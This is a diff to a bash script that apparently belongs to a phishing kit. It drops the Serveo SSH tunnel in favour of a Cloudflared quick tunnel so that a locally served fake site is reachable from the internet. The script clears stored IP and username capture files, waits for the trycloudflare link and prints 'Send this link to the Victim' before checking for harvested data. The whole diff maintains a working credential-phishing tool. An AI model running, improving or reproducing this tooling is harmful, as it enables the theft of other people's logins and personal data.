@@ -293,45 +293,41 @@ ip_location() {
 
 start() {
     if [[ -e sites/$website/ip.txt ]]; then
-    rm -rf sites/$website/ip.txt
-
+        rm -rf sites/$website/ip.txt
     fi
     if [[ -e sites/$website/usernames.txt ]]; then
-    rm -rf sites/$website/usernames.txt
-
+        rm -rf sites/$website/usernames.txt
     fi
-    printf "\n"
-    printf "${GREEN}[1]${ORANGE} Localhost\n"
-    printf "${GREEN}[2]${ORANGE} Serveo.net\n"
-    printf "\n"
-    read -p "${GREEN}[+]${YELLOW} Tunnel Option -->> " tunnel
-    if [[ $tunnel == 1 ]]; then
-    printf "${RED}[&]${BLUE} Starting php server ...\n"
-    cd sites/$website && php -S 127.0.0.1:3333 > /dev/null 2>&1 &
-    sleep 2
-
-    printf "${RED}(*) ${YELLOW}Send this link to the Victim: ${CYAN} http://127.0.0.1:3333 \n" 
-    checkfound 
-    elif [[ $tunnel == 2 ]]; then
     tunnel
-    else
-    printf "Invaild Option ...\n"
-    fi
 }
+
 tunnel() {
     printf "${RED}[&]${BLUE} Starting PHP server ...\n"
     cd sites/$website && php -S 127.0.0.1:3333 > /dev/null 2>&1 &
     sleep 2
-    printf "${RED}[&]${BLUE} Starting Serveo server ...\n"
+    printf "${RED}[&]${BLUE} Starting Cloudflared tunnel ...\n"
 
-    ssh -R 80:localhost:3333 serveo.net > serveo_log.txt 2>&1 &
-    sleep 10
+    # Start cloudflared tunnel
+    cloudflared tunnel --url http://127.0.0.1:3333 > cloudflared_log.txt 2>&1 &
 
-    link=$(grep -Eo '(https)://[^/"]+(.serveo.net)' serveo_log.txt | head -n 1)
+    link=""
+    count=0
+    printf "${ORANGE}Waiting for Cloudflared tunnel link ...\n"
+    while [[ -z "$link" && $count -lt 30 ]]; do
+        sleep 1
+        link=$(grep -o 'https://[-a-zA-Z0-9@:%._\+~#=]\{1,\}.trycloudflare.com' cloudflared_log.txt | head -n 1)
+        ((count++))
+    done
 
-    printf "${RED}(*) ${YELLOW}Send this link to the Victim: ${CYAN}%s \n" "$link"
-    printf "\n"
-    checkfound
+    if [[ -n "$link" ]]; then
+        printf "${RED}(*) ${YELLOW}Send this link to the Victim: ${CYAN}%s \n" "$link"
+        printf "\n"
+        checkfound
+    else
+        printf "${RED}Cloudflared tunnel link generate nahi hua. cloudflared_log.txt dekh ke troubleshoot karo.\n"
+        pkill -f "cloudflared tunnel" 2>/dev/null
+        exit 1
+    fi
 }
 
 checkfound() {
@@ -471,6 +467,7 @@ Need() {
     command -v unzip > /dev/null 2>&1 || { echo >&2 "I require unzip but it's not installed. Install it. Please Run install.sh "; exit 1 ; }
     command -v curl > /dev/null 2>&1 || { echo >&2 "I require curl but it's not installed. Install it. Please Run install.sh "; exit 1 ; }
     command -v figlet toilet > /dev/null 2>&1 || { echo >&2 "I require figlet toilet but it's not installed. Install it. Please Run install.sh "; exit 1 ; }
+    command -v cloudflared > /dev/null 2>&1 || { echo >&2 "I require cloudflared but it's not installed. Install it. Please Run install.sh "; exit 1 ; }
 }
 Banner() {
     clear
